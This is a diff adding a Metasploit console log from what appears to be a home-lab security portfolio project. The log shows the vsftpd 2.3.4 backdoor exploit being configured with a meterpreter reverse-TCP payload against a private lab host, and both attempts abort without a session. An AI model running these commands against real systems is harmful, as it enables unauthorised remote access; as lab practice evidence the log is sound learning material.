@@ -1,0 +1,31 @@
+[1m[34m[*][0m Spooling to file /home/kali/cybersecurity-portfolio/project-02-metasploit/evidence/metasploit-session.txt...
+[4mmsf[0m [0m> clear
+[0m[1m[34m[*][0m exec: clear
+
+[4mmsf[0m [0m> use exploit/unix/ftp/vsftpd_234_backdoor
+[0m[1m[34m[*][0m Using configured payload cmd/linux/http/x86/meterpreter_reverse_tcp
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set RHOSTS 192.168.56.20
+[0mRHOSTS => 192.168.56.20
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set RPORT 21
+[0mRPORT => 21
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set LHOST 192.168.56.10
+[0mLHOST => 192.168.56.10
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> exploit
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.10:4444 
+[1m[34m[*][0m 192.168.56.20:21 - Running automatic check ("set AutoCheck false" to disable)
+[1m[31m[-][0m 192.168.56.20:21 - The port used by the backdoor bind listener is already open/in-use (6200/TCP)
+[1m[31m[-][0m 192.168.56.20:21 - Exploit aborted due to failure: unknown: Cannot reliably check exploitability. Backdoor bind listener port 6200 is already open "set ForceExploit true" to override check result.
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set LPORTT[K 3000
+[0mLPORT => 3000
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set LPORT 3000[P[P[P[P[P[P[Pexploit
+[0m[1m[34m[*][0m Started reverse TCP handler on 192.168.56.10:3000 
+[1m[34m[*][0m 192.168.56.20:21 - Running automatic check ("set AutoCheck false" to disable)
+[1m[31m[-][0m 192.168.56.20:21 - The port used by the backdoor bind listener is already open/in-use (6200/TCP)
+[1m[31m[-][0m 192.168.56.20:21 - Exploit aborted due to failure: unknown: Cannot reliably check exploitability. Backdoor bind listener port 6200 is already open "set ForceExploit true" to override check result.
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> CLEAR[K[K[K[K[Kclear
+[0m[1m[34m[*][0m exec: clear
+
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> spool off
+[0m
